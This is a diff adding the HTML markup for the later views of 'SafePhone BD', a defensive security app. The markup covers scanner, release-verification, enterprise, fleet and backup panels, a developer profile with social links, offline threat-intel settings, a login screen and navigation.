+        <button id="devwsScanBtn" type="button" class="primary" data-i18n2="devwsScanBtn"></button>
+        <div id="devwsSummary" aria-live="polite"></div>
+        <div id="devwsFindings"></div>
+        <div id="devwsDeps"></div>
+        <label for="devwsRule" data-i18n2="devwsRuleLabel"></label>
+        <textarea id="devwsRule" rows="5" spellcheck="false" aria-label="Custom rule JSON"></textarea>
+        <button id="devwsRuleBtn" type="button" class="ghost" data-i18n2="devwsRuleBtn"></button>
+        <button id="devwsSarifBtn" type="button" class="ghost">SARIF</button>
+        <button id="devwsJsonBtn" type="button" class="ghost">JSON</button>
+        <button id="devwsCsvBtn" type="button" class="ghost">CSV</button>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-release" hidden>
+        <h2 data-i18n2="toolRelease"></h2>
+        <p class="note" data-i18n2="releaseNote"></p>
+        <p class="note" id="releaseActionResult" aria-live="polite"></p>
+        <div id="releaseVersions" aria-live="polite"></div>
+        <div id="releaseSummary" aria-live="polite"></div>
+        <label for="releaseManifest" data-i18n2="releaseManifestLabel"></label>
+        <textarea id="releaseManifest" rows="6" spellcheck="false" aria-label="Release manifest JSON"></textarea>
+        <label for="releaseGates" data-i18n2="releaseGateLabel"></label>
+        <textarea id="releaseGates" rows="6" spellcheck="false" aria-label="Gate report JSON"></textarea>
+        <button id="releaseImportBtn" type="button" class="primary" data-i18n2="releaseImportBtn"></button>
+        <label for="releaseUpdate" data-i18n2="releaseUpdateLabel"></label>
+        <textarea id="releaseUpdate" rows="6" spellcheck="false" aria-label="Update manifest JSON"></textarea>
+        <label for="releasePubKey" data-i18n2="releasePubKeyLabel"></label>
+        <input id="releasePubKey" type="text" autocomplete="off" spellcheck="false" aria-label="Update public key SPKI base64">
+        <button id="releaseVerifyBtn" type="button" class="primary" data-i18n2="releaseVerifyBtn"></button>
+        <div id="releaseVerifyResult" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-enterprise" hidden>
+        <h2 data-i18n2="toolEnterprise"></h2>
+        <p class="note" data-i18n2="enterpriseNote"></p>
+        <p class="note" id="enterpriseActionResult" aria-live="polite"></p>
+        <div id="enterpriseSummary" aria-live="polite"></div>
+        <label for="enterpriseOrgName" data-i18n2="enterpriseOrgLabel"></label>
+        <input id="enterpriseOrgName" type="text" autocomplete="off" aria-label="Organization name">
+        <button id="enterpriseCreateBtn" type="button" class="primary" data-i18n2="enterpriseCreateBtn"></button>
+        <label for="enterpriseInviteUser" data-i18n2="enterpriseInviteLabel"></label>
+        <input id="enterpriseInviteUser" type="text" autocomplete="off" aria-label="Invite username">
+        <label for="enterpriseInviteRole">Role</label>
+        <input id="enterpriseInviteRole" type="text" autocomplete="off" value="security-analyst" aria-label="Invite role">
+        <button id="enterpriseInviteBtn" type="button" class="ghost" data-i18n2="enterpriseInviteBtn"></button>
+        <label for="enterpriseAcceptToken" data-i18n2="enterpriseAcceptLabel"></label>
+        <input id="enterpriseAcceptToken" type="text" autocomplete="off" spellcheck="false" aria-label="Invitation token">
+        <button id="enterpriseAcceptBtn" type="button" class="ghost" data-i18n2="enterpriseAcceptBtn"></button>
+        <label for="enterpriseRecordTitle" data-i18n2="enterpriseRecordLabel"></label>
+        <input id="enterpriseRecordTitle" type="text" autocomplete="off" aria-label="Tenant record title">
+        <button id="enterpriseRecordBtn" type="button" class="ghost" data-i18n2="enterpriseRecordBtn"></button>
+        <button id="enterpriseReviewBtn" type="button" class="ghost" data-i18n2="enterpriseReviewBtn"></button>
+        <button id="enterpriseExportBtn" type="button" class="ghost" data-i18n2="enterpriseExportBtn"></button>
+        <div id="enterpriseLists" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-fleet" hidden>
+        <h2 data-i18n2="toolFleet"></h2>
+        <p class="note" data-i18n2="fleetNote"></p>
+        <label for="fleetUrl" data-i18n2="fleetUrlLabel"></label>
+        <input id="fleetUrl" type="url" autocomplete="off" spellcheck="false" placeholder="https://safephone.example.com" aria-label="Server URL">
+        <label for="fleetUser" data-i18n2="fleetUserLabel"></label>
+        <input id="fleetUser" type="text" autocomplete="username" aria-label="Username">
+        <label for="fleetPass" data-i18n2="fleetPassLabel"></label>
+        <input id="fleetPass" type="password" autocomplete="current-password" aria-label="Password">
+        <button id="fleetConnectBtn" type="button" class="primary" data-i18n2="fleetConnectBtn"></button>
+        <button id="fleetDisconnectBtn" type="button" class="ghost" data-i18n2="fleetDisconnectBtn"></button>
+        <div id="fleetSummary" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-dr" hidden>
+        <h2 data-i18n2="toolDr"></h2>
+        <p class="note" data-i18n2="drNote"></p>
+        <label for="drUrl" data-i18n2="fleetUrlLabel"></label>
+        <input id="drUrl" type="url" autocomplete="off" spellcheck="false" placeholder="https://safephone.example.com" aria-label="Server URL">
+        <label for="drUser" data-i18n2="fleetUserLabel"></label>
+        <input id="drUser" type="text" autocomplete="username" aria-label="Username">
+        <label for="drPass" data-i18n2="fleetPassLabel"></label>
+        <input id="drPass" type="password" autocomplete="current-password" aria-label="Password">
+        <button id="drConnectBtn" type="button" class="primary" data-i18n2="drConnectBtn"></button>
+        <button id="drBackupBtn" type="button" class="ghost" data-i18n2="drBackupBtn"></button>
+        <button id="drDrillBtn" type="button" class="ghost" data-i18n2="drDrillBtn"></button>
+        <button id="drDisconnectBtn" type="button" class="ghost" data-i18n2="fleetDisconnectBtn"></button>
+        <div id="drSummary" aria-live="polite"></div>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-report" hidden>
+        <h2 data-i18n2="toolReport"></h2>
+        <p data-i18n2="reportNote"></p>
+        <div id="reportSummary" aria-live="polite"></div>
+        <button id="reportJsonBtn" type="button" class="primary" data-i18n2="downloadJson"></button>
+        <button id="reportHtmlBtn" type="button" class="primary" data-i18n2="downloadHtml"></button>
+      </section>
+
+      <p id="status" role="status"></p>
+      <section class="card" id="result" aria-live="polite" hidden></section>
+    </section>
+
+    <section id="view-settings" hidden>
+      <div class="page-head"><div><h2 class="page-title" data-i18n2="settingsTitle"></h2></div></div>
+      <section class="panel settings-panel"><div class="settings-list" id="settingsList"></div></section>
+    </section>
+
+    <section id="view-developer" hidden aria-labelledby="devHeading">
+      <div class="page-head"><div><h2 class="page-title" id="devHeading" data-i18n2="devTitle"></h2>
+      <p class="page-sub" data-i18n2="devSub"></p></div></div>
+      <section class="panel dev-profile">
+        <span class="brand-mark dev-mark" aria-hidden="true"><svg viewBox="302 220 420 584" aria-hidden="true"><path class="s-silver" d="M572,240 L410.93,240 L322.74,447.87 L562.74,615.87 L538.93,672 L356,672 L356,784 L613.07,784 L701.26,576.13 L461.26,408.13 L485.07,352 L516,352 Z"/><path class="s-red" d="M596,240 L668,240 L668,352 L540,352 Z"/></svg></span>
+        <div class="dev-profile-main">
+          <p class="dev-kicker">SAFEPHONE BD · v2.0.0</p>
+          <h3 class="dev-name">DARK IBRAHIM</h3>
+          <p class="dev-role" data-i18n2="devRole"></p>
+          <p class="dev-bio" data-i18n2="devBio"></p>
+          <h4 class="dev-philosophy-title" data-i18n2="devPhilosophyTitle"></h4>
+          <p class="dev-philosophy" data-i18n2="devPhilosophy"></p>
+          <p class="dev-credit"><strong data-i18n2="devCredit"></strong><span data-i18n2="devIndependent"></span></p>
+        </div>
+      </section>
+      <h3 class="dev-section-title" data-i18n2="devLinksTitle"></h3>
+      <p class="page-sub dev-section-sub" data-i18n2="devLinksSub"></p>
+      <div class="dev-grid">
+          <a class="dev-card" href="https://www.facebook.com/profile.php?id=61597188071401" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devFbAria" aria-label="devFbName">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-facebook"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devFbName"></strong><span class="dev-card-desc" data-i18n2="devFbDesc"></span><span class="dev-card-handle">facebook.com/profile.php?id=61597188071401</span></span>
+            <span class="dev-card-action"><span data-i18n2="devFbAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-card" href="https://t.me/Hunter_1B4H14" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devTgAria" aria-label="devTgName">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-telegram"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devTgName"></strong><span class="dev-card-desc" data-i18n2="devTgDesc"></span><span class="dev-card-handle">t.me/Hunter_1B4H14</span></span>
+            <span class="dev-card-action"><span data-i18n2="devTgAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-card" href="https://t.me/Darkhunterhex" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devChAria" aria-label="devChName">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-telegram"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devChName"></strong><span class="dev-card-desc" data-i18n2="devChDesc"></span><span class="dev-card-handle">t.me/Darkhunterhex</span></span>
+            <span class="dev-card-action"><span data-i18n2="devChAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-card" href="https://darkibrahim193-tech.github.io/" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devWebAria" aria-label="devWebName">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-globe"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devWebName"></strong><span class="dev-card-desc" data-i18n2="devWebDesc"></span><span class="dev-card-handle">darkibrahim193-tech.github.io</span></span>
+            <span class="dev-card-action"><span data-i18n2="devWebAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-card" href="https://ibrahim-web-studio.github.io/" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devStudioAria" aria-label="devStudioName">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-building"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devStudioName"></strong><span class="dev-card-desc" data-i18n2="devStudioDesc"></span><span class="dev-card-handle">ibrahim-web-studio.github.io</span></span>
+            <span class="dev-card-action"><span data-i18n2="devStudioAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-card" href="https://github.com/darkibrahim193-tech" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devGh1Aria" aria-label="devGh1Name">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-git"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devGh1Name"></strong><span class="dev-card-desc" data-i18n2="devGh1Desc"></span><span class="dev-card-handle">github.com/darkibrahim193-tech</span></span>
+            <span class="dev-card-action"><span data-i18n2="devGhAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-card" href="https://github.com/ibrahim-web-studio" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devGh2Aria" aria-label="devGh2Name">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-git"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devGh2Name"></strong><span class="dev-card-desc" data-i18n2="devGh2Desc"></span><span class="dev-card-handle">github.com/ibrahim-web-studio</span></span>
+            <span class="dev-card-action"><span data-i18n2="devGhAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+      </div>
+      <h3 class="dev-section-title" data-i18n2="devResourcesTitle"></h3>
+      <p class="page-sub dev-section-sub" data-i18n2="devResourcesSub"></p>
+      <div class="dev-resources">
+          <a class="dev-resource" href="https://darkibrahim193-tech.github.io/" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devWebAria" aria-label="devResTools">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-tools"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devResTools"></strong><span class="dev-card-desc" data-i18n2="devResToolsDesc"></span><span class="dev-card-handle">darkibrahim193-tech.github.io</span></span>
+            <span class="dev-card-action"><span data-i18n2="devWebAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-resource" href="https://github.com/darkibrahim193-tech" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devGh1Aria" aria-label="devResSoftware">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-shield"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devResSoftware"></strong><span class="dev-card-desc" data-i18n2="devResSoftwareDesc"></span><span class="dev-card-handle">github.com/darkibrahim193-tech</span></span>
+            <span class="dev-card-action"><span data-i18n2="devGhAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <a class="dev-resource" href="https://ibrahim-web-studio.github.io/" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devStudioAria" aria-label="devResWeb">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-building"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devResWeb"></strong><span class="dev-card-desc" data-i18n2="devResWebDesc"></span><span class="dev-card-handle">ibrahim-web-studio.github.io</span></span>
+            <span class="dev-card-action"><span data-i18n2="devStudioAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+          <button type="button" class="dev-resource" id="devDocsBtn" data-i18n2-aria="devResDocs" aria-label="devResDocs">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-report"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devResDocs"></strong><span class="dev-card-desc" data-i18n2="devResDocsDesc"></span><span class="dev-card-handle">SafePhone BD · Release / Guides</span></span>
+            <span class="dev-card-action"><span data-i18n2="devResDocsAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </button>
+          <a class="dev-resource" href="https://t.me/Darkhunterhex" target="_blank" rel="noopener noreferrer" data-i18n2-aria="devChAria" aria-label="devResUpdates">
+            <span class="dev-card-icon" aria-hidden="true"><svg class="icon"><use href="#i-telegram"></use></svg></span>
+            <span class="dev-card-main"><strong data-i18n2="devResUpdates"></strong><span class="dev-card-desc" data-i18n2="devResUpdatesDesc"></span><span class="dev-card-handle">t.me/Darkhunterhex</span></span>
+            <span class="dev-card-action"><span data-i18n2="devChAction"></span><svg class="icon" aria-hidden="true"><use href="#i-external"></use></svg></span>
+          </a>
+      </div>
+      <h3 class="dev-section-title" data-i18n2="ownTitle"></h3>
+      <section class="panel ownership-panel" id="ownershipPanel" aria-labelledby="ownershipHeading">
+        <h4 class="ownership-heading" id="ownershipHeading" data-i18n2="ownCopyright"></h4>
+        <p class="ownership-watermark" data-i18n2="ownWatermark"></p>
+        <p class="ownership-line"><strong data-i18n2="devCredit"></strong><span data-i18n2="devIndependent"></span></p>
+        <p class="ownership-line" data-i18n2="ownLicenseName"></p>
+        <p class="ownership-line" data-i18n2="ownLicenseSummary"></p>
+        <p class="ownership-line" data-i18n2="ownVersion"></p>
+        <p class="ownership-line" data-i18n2="ownThirdParty"></p>
+        <p class="ownership-links">
+          <a href="https://darkibrahim193-tech.github.io/" target="_blank" rel="noopener noreferrer">darkibrahim193-tech.github.io</a>
+          <a href="https://github.com/darkibrahim193-tech" target="_blank" rel="noopener noreferrer">github.com/darkibrahim193-tech</a>
+          <a href="https://t.me/Hunter_1B4H14" target="_blank" rel="noopener noreferrer">t.me/Hunter_1B4H14</a>
+        </p>
+        <p class="ownership-status" role="status"><span data-i18n2="ownStatusLabel"></span> <strong id="ownershipStatus"></strong></p>
+      </section>
+    </section>
+    <section id="view-offline" hidden aria-labelledby="offlineHeading">
+      <div class="page-head"><div><h2 class="page-title" id="offlineHeading" data-i18n2="offlineTitle"></h2>
+      <p class="page-sub" data-i18n2="offlineSub"></p></div></div>
+      <section class="panel offline-panel">
+        <p class="offline-conn" id="offlineConnState" role="status"></p>
+        <p class="note" data-i18n2="connNote"></p>
+        <div class="offline-counts" id="offlineCounts"></div>
+      </section>
+      <section class="panel offline-panel">
+        <h3 data-i18n2="offlineIntelTitle"></h3>
+        <div id="offlineIntelBox" aria-live="polite"></div>
+        <div class="offline-actions">
+          <button id="offlineSyncKevBtn" type="button" class="primary" data-i18n2="offlineIntelSyncKev"></button>
+          <button id="offlineIntelImportBtn" type="button" class="ghost" data-i18n2="intelImportBtn"></button>
+          <button id="offlineIntelClearBtn" type="button" class="ghost" data-i18n2="offlineIntelClear"></button>
+        </div>
+        <p class="note" id="offlineSyncResult" aria-live="polite"></p>
+      </section>
+      <section class="panel offline-panel">
+        <h3 data-i18n2="offlineStorageTitle"></h3>
+        <p class="note" data-i18n2="offlineStorageNote"></p>
+        <p id="offlineStorageUsage" role="status"></p>
+        <p class="note warn" id="offlineHistoryNote" aria-live="polite" hidden></p>
+        <div class="offline-actions">
+          <button id="offlineHistoryExportBtn" type="button" class="ghost" data-i18n2="offlineHistoryExport"></button>
+          <button id="offlineClearAllBtn" type="button" class="ghost" data-i18n2="clearAllData"></button>
+        </div>
+      </section>
+      <section class="panel offline-panel">
+        <h3 data-i18n2="offlineMatrixTitle"></h3>
+        <div id="offlineMatrix"></div>
+      </section>
+      <section class="panel offline-panel">
+        <h3 data-i18n2="offlineLimitsTitle"></h3>
+        <p class="note" data-i18n2="offlineLimits"></p>
+      </section>
+    </section>
+    <section id="view-auth" hidden>
+      <section class="auth-card" aria-labelledby="authHeading">
+        <div class="auth-art" aria-hidden="true"><span class="brand-mark brand-lg" aria-hidden="true"><svg viewBox="302 220 420 584"><path class="s-silver" d="M572,240 L410.93,240 L322.74,447.87 L562.74,615.87 L538.93,672 L356,672 L356,784 L613.07,784 L701.26,576.13 L461.26,408.13 L485.07,352 L516,352 Z"/><path class="s-red" d="M596,240 L668,240 L668,352 L540,352 Z"/></svg></span></div>
+        <h2 id="authHeading" class="auth-brand">SafePhone BD</h2>
+        <p class="auth-owner">DARK IBRAHIM</p>
+        <p class="auth-motto">WE DEFEND, NOT DESTROY</p>
+        <p class="note auth-note" data-i18n2="authNote"></p>
+        <p class="note" id="authStatus" aria-live="polite"></p>
+        <label for="authUsername" data-i18n2="identityUsername"></label>
+        <input id="authUsername" type="text" autocomplete="username" spellcheck="false">
+        <label for="authPassword" data-i18n2="identityPassword"></label>
+        <input id="authPassword" type="password" autocomplete="current-password">
+        <button id="authLoginBtn" type="button" class="btn btn-hero-primary auth-btn" data-i18n2="authLogin"></button>
+        <button id="authRegisterBtn" type="button" class="btn btn-hero-ghost auth-btn" data-i18n2="authRegister"></button>
+        <button id="authFullBtn" type="button" class="ghost" data-i18n2="authOpenFull"></button>
+        <p class="note" id="authResult" aria-live="polite"></p>
+      </section>
+    </section>
+  </main>
+
+  <footer class="app-footer">
+    <span data-i18n2="footerPowered"></span>
+    <span class="footer-watermark" data-i18n2="ownWatermark"></span>
+    <span class="footer-links">
+      <button type="button" class="footer-link" id="footerDeveloperBtn" data-i18n2="navDeveloper"></button>
+      <button type="button" class="footer-link" id="footerPrivacyBtn" data-i18n2="footerPrivacy"></button>
+      <a href="https://t.me/Hunter_1B4H14" target="_blank" rel="noopener noreferrer" data-i18n2="footerSupport"></a>
+    </span>
+  </footer>
+    </div>
+  </div>
+</div>
+<nav class="bottom-nav" aria-label="SafePhone BD">
+  <button type="button" data-nav="dashboard" aria-current="page" aria-label="Dashboard" data-i18n2-aria="navDashboard">
+    <svg class="icon" aria-hidden="true"><use href="#i-dashboard"></use></svg>
+    <span data-i18n2="navDashboard"></span>
+  </button>
+  <button type="button" data-nav="tools" aria-label="Tools" data-i18n2-aria="navTools">
+    <svg class="icon" aria-hidden="true"><use href="#i-tools"></use></svg>
+    <span data-i18n2="navTools"></span>
+  </button>
+  <button type="button" data-bottom-tool="report" aria-label="Report" data-i18n2-aria="bottomReport">
+    <svg class="icon" aria-hidden="true"><use href="#i-report"></use></svg>
+    <span data-i18n2="bottomReport"></span>
+  </button>
+  <button type="button" data-bottom-tool="source" aria-label="Scan" data-i18n2-aria="navScanner">
+    <svg class="icon" aria-hidden="true"><use href="#i-radar"></use></svg>
+    <span data-i18n2="bottomScan"></span>
+  </button>
+  <button type="button" id="bottomMoreBtn" aria-label="More" data-i18n2-aria="bottomMore" aria-expanded="false" aria-controls="sidebar">
+    <svg class="icon" aria-hidden="true"><use href="#i-more"></use></svg>
+    <span data-i18n2="bottomMore"></span>
+  </button>
+</nav>
+<div id="toast" class="toast" role="status" aria-live="polite" hidden></div>
+<dialog id="confirmDialog" class="dialog" aria-labelledby="confirmTitle">
+  <h2 id="confirmTitle"></h2>
+  <p id="confirmBody"></p>
+  <div class="dialog-actions">
+    <button id="confirmCancel" type="button" class="btn" data-i18n2="cancel"></button>
+    <button id="confirmOk" type="button" class="btn btn-destructive" data-i18n2="confirmDelete"></button>
+  </div>
+</dialog>
+<script type="module" src="main.js"></script>
+</body>
+</html>
